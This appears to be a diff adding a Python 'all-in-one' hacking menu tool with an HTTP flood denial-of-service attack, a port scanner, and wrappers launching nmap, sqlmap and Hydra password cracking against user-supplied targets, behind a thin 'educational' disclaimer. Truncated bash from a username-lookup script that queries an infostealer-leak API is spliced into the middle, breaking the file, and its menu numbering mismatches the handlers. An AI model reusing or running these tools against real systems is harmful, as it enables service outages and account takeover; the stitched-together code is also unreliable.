@@ -1,0 +1,335 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+# ============================================================
+# ⚠️ DISCLAIMER – EDUCATIONAL PURPOSE ONLY ⚠️
+# ============================================================
+# This tool is for learning purposes only.
+# Use it ONLY on your own devices.
+# The author is NOT responsible for any misuse.
+# ============================================================
+
+import os
+import sys
+import subprocess
+import time
+
+# =============================================
+#       DISCLAIMER
+# =============================================
+def disclaimer():
+    print("\n" + "=" * 60)
+    print("⚠️  IMPORTANT – EDUCATIONAL PURPOSE ONLY")
+    print("Use this tool ONLY on your own devices.")
+    print("The author is NOT responsible for any misuse.")
+    print("=" * 60)
+    confirm = input("\nDo you agree? (yes/no): ").strip().lower()
+    if confirm != "yes":
+        print("❌ Aborted.")
+        sys.exit()
+    os.system('clear')
+
+# =============================================
+#       TOOL 1: DOS ATTACK (HTTP Flood)
+# =============================================
+def dos_attack():
+    print("\n🛠️  DOS Attack Tool")
+    target = input("📡 Enter target URL (e.g., http://localhost:8080): ").strip()
+    if not target:
+        target = "http://localhost:8080"
+    try:
+        threads = int(input("⚙️  Number of threads (50-20000): ").strip())
+    except:
+        threads = 50
+
+    print(f"\n🎯 Target: {target}")
+    print(f"🧵 Threads: {threads}")
+    print("🔴 Press Ctrl+C to stop\n")
+
+    import requests
+    import threading
+
+    def flood():
+        while True:
+            try:
+                requests.get(target, timeout=1)
+            except:
+                pass
+
+    for _ in range(threads):
+        t = threading.Thread(target=flood)
+        t.daemon = True
+        t.start()
+
+    try:
+        while True:
+            time.sleep(1)
+    except KeyboardInterrupt:
+        print("\n🛑 Stopped.")
+
+# =============================================
+#       TOOL 2: PORT SCANNER
+# =============================================
+def port_scanner():
+    print("\n🔍 Port Scanner")
+    target = input("📡 Enter target IP: ").strip()
+    try:
+        start_port = int(input("🔢 Start port: ").strip())
+        end_port = int(input("🔢 End port: ").strip())
+    except:
+        print("❌ Invalid input.")
+        return
+
+    import socket
+    print(f"\n🔍 Scanning {target} from {start_port} to {end_port}...\n")
+    open_ports = []
+    for port in range(start_port, end_port + 1):
+        sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        sock.settimeout(0.5)
+        result = sock.connect_ex((target, port))
+        if result == 0:
+            print(f"[+] Port {port} is OPEN")
+            open_ports.append(port)
+        sock.close()
+
+    if not open_ports:
+        print("❌ No open ports found.")
+
+# =============================================
+#       TOOL 3: Nmap SCANNER
+# =============================================
+def nmap_tool():
+    print("\n🌐 Nmap Scanner")
+    target = input("📡 Enter target (IP or Domain): ").strip()
+    ports = input("🔢 Ports (e.g., 22,80,443 or 1-1000): ").strip() or "1-1000"
+    options = input("⚙️  Options (e.g., -sV -O): ").strip() or "-sV"
+
+    try:
+        cmd = ["nmap", options, "-p", ports, target]
+        print(f"\n[+] Running: {' '.join(cmd)}\n")
+        result = subprocess.run(cmd, capture_output=True, text=True)
+        print(result.stdout)
+        if result.stderr:
+            print(f"⚠️ {result.stderr}")
+    except FileNotFoundError:
+        print("❌ Nmap not installed. Run: pkg install nmap")
+    except Exception as e:
+        print(f"⚠️ Error: {e}")
+
+# =============================================
+#       TOOL 4: IP LOGGER 
+# =============================================
+def ip_logger():
+    print("\n📡 IP Logger (Simulation)")
+    target = input("📡 Enter URL to test: ").strip()
+    if not target:
+        target = "https://example.com"
+
+    import requests
+    try:
+        response = requests.get(target, timeout=5)
+        ip = response.raw._connection.sock.getpeername()[0]
+        print(f"[+] Detected IP: {ip}")
+        print(f"[+] Approximate location: (simulated) Unknown")
+    except Exception as e:
+        print(f"❌ Connection failed: {e}")
+
+# =============================================
+#       TOOL 5: SQLMAP
+# =============================================
+def sqlmap_tool():
+    print("\n🗄️  SQLmap Tool")
+    url = input("📡 Enter target URL: ").strip()
+    if not url:
+        print("❌ URL required.")
+        return
+
+    try:
+        cmd = ["sqlmap", "-u", url, "--batch", "--level=1"]
+        print(f"\n[+] Running: {' '.join(cmd)}\n")
+        result = subprocess.run(cmd, capture_output=True, text=True)
+        print(result.stdout)
+        if result.stderr:
+            print(f"⚠️ {result.stderr}")
+    except FileNotFoundError:
+        print("❌ SQLmap not installed. Run: pkg install sqlmap")
+    except Exception as e:
+        print(f"⚠️ Error: {e}")
+
+# =============================================
+#       TOOL 6: HYDRA (Password Cracker)
+# =============================================
+def hydra_tool():
+    print("\n🔐 Hydra Tool")
+    service = input("🔐 Service (ssh/ftp/http): ").strip()
+    target = input("📡 Target IP: ").strip()
+    user = input("👤 Username: ").strip()
+    wordlist = input("📂 Wordlist path: ").strip()
+
+    if not all([service, target, user, wordlist]):
+        print("❌ All fields are required.")
+        return
+
+    try:
+        cmd = ["hydra", "-l", user, "-P", wordlist, target, service]
+        print(f"\n[+] Running: {' '.join(cmd)}\n")
+        result = subprocess.run(cmd, capture_output=True, text=True)
+        print(result.stdout)
+        if result.stderr:
+            print(f"⚠️ {result.stderr}")
+    except FileNotFoundError:
+        print("❌ Hydra not installed. Run: pkg install hydra")
+    except Exception as e:
+        print(f"⚠️ Error: {e}")
+#=====================================================
+#                   user finder  
+#               test number 1 
+#=====================================================
+trap 'printf "\n";partial;exit 1' 2
+
+
+banner() {
+
+   printf "\e[1;77m __   __  ______  _______  ______      _______  ___  _>
+   printf "\e[1;77m|  | |  ||      ||       ||    _ |    |       ||   || >
+   printf "\e[1;77m|  | |  ||  ____||    ___||   | ||    |    ___||   || >
+   printf "\e[1;77m|  |_|  || |____ |   |___ |   |_||_   |   |___ |   || >
+   printf "\e[1;77m|       ||____  ||    ___||    __  |  |    ___||   || >
+   printf "\e[1;77m|       | ____| ||   |___ |   |  | |  |   |    |   || >
+   printf "\e[1;77m|_______||______||_______||___|  |_|  |___|    |___||_>
+   printf "\n"
+   printf "\e[1;93m             .:.:;..\e[0m\e[1;77m UserFinder v1.0 Deve>
+   printf "\n"
+
+
+}
+
+if [[ -e $username.txt ]]; then
+printf "\e[1;92m[\e[0m\e[1;77m+\e[0m\e[1;92m] Saved:\e[0m\e[1;77m %s.t>
+fi
+
+}
+
+
+check_file() {
+if [[ -e $username.txt ]]; then
+printf "\e[1;92m[\e[0m\e[1;77mx\e[0m\e[1;92m] Removing previous file:\>
+printf "\n\n"
+rm -rf $username.txt
+else
+printf "\n"
+fi
+
+}
+
+global_IS() {
+printf "\e[1;92m[\e[0m\e[1;77m>\e[0m\e[1;92m] Checking username\e[0m\e>
+response=$(curl -s "https://cavalier.hudsonrock.com/api/json/v2/osint->
+if [[ $(jq -r '.stealers | length' <<< "$response") -eq 0 ]]; then
+    printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] No result found\n\n"
+else
+    while IFS= read -r line; do
+        date_compromised=$(jq -r '.date_compromised' <<< "$line")
+        operating_system=$(jq -r '.operating_system' <<< "$line")
+        computer_name=$(jq -r '.computer_name' <<< "$line")
+        antiviruses=$(jq -r '.antiviruses' <<< "$line")
+        ip=$(jq -r '.ip' <<< "$line")
+
+        printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] date compromised>
+        printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] operating system>
+        printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] anti viruses    >
+        printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] computer name   >
+        printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] ip address      >
+        printf "\n"
+    done <<< "$(jq -c '.stealers[]' <<< "$response")"
+fi
+}
+scanner() {
+
+printf "\e[1;92m[\e[0m\e[1;77m>\e[0m\e[1;92m] Checking username\e[0m\e>
+
+## INSTAGRAM
+
+check_insta=$(curl -s -H "Accept-Language: en" "https://www.instagram.>
+printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] Instagram: \e[0m"
+
+if [[ $check_insta == *'1'* ]]; then
+printf "\e[1;92m Found!\e[0m https://www.instagram.com/%s\n" $username
+printf "https://www.instagram.com/%s\n" $username > $username.txt
+elif [[ $check_insta == *'0'* ]]; then
+printf "\e[1;93mNot Found!\e[0m\n"
+fi
+
+## Facebook
+
+printf "\e[1;77m[\e[0m\e[1;92m+\e[0m\e[1;77m] Facebook: \e[0m"
+check_face=$(curl -s "https://www.facebook.com/$username" -L -H "Accep>
+
+
+if [[ $check_face == *'1'* ]]; then
+printf "\e[1;92m Found!\e[0m https://www.facebook.com/%s\n" $username
+printf "https://www.facebook.com/%s\n" $username >> $username.txt
+elif [[ $check_face == *'0'* ]]; then
+printf "\e[1;93mNot Found!\e[0m\n"
+
+# =============================================
+#       MAIN MENU
+# =============================================
+def show_menu():
+    print("\n" + "=" * 60)
+    print("🛠️  All_in_one Tool – Educational Purpose Only")
+    print("=" * 60)
+    print("[1]  DOS Attack (HTTP Flood)")
+    print("[2]  Port Scanner")
+    print("[3]  Nmap Scanner")
+    print("[4]  IP Logger (Simulation)")
+    print("[5]  SQLmap")
+    print("[6]  Hydra (Password Cracker)")
+    print("[7]  UserFinder (test)")
+    print("[8]  Update Tools (git pull)")
+    print("[0]  Exit")
+    print("=" * 60)
+
+# =============================================
+#       UPDATE TOOLS
+# =============================================
+def update_tools():
+    print("\n📦 Updating tools...")
+    subprocess.run(["git", "pull"])
+    subprocess.run(["pip", "install", "-r", "requirements.txt", "--upgrade"])
+    print("✅ Update complete.")
+
+# =============================================
+#       MAIN LOOP
+# =============================================
+def main():
+    disclaimer()
+    while True:
+        show_menu()
+        choice = input("⚙️  Enter your choice: ").strip()
+
+        if choice == "0":
+            print("thank u for use code if u have problem dev1 acc tiktok:crypto00082 dev2 insta:youssef______4180 👋 Goodbye.")
+            break
+        elif choice == "1":
+            dos_attack()
+        elif choice == "2":
+            port_scanner()
+        elif choice == "3": 
+            nmap_tool()
+        elif choice == "4":
+            ip_logger()
+        elif choice == "5":
+            sqlmap_tool()
+        elif choice == "6":
+            hydra_tool()
+        elif choice == "7":
+            update_tools()
+        else:
+            print("❌ Invalid choice.")
+
+        input("\nPress Enter to continue...")
+        os.system('clear')
+
+if __name__ == "__main__":
+    main()
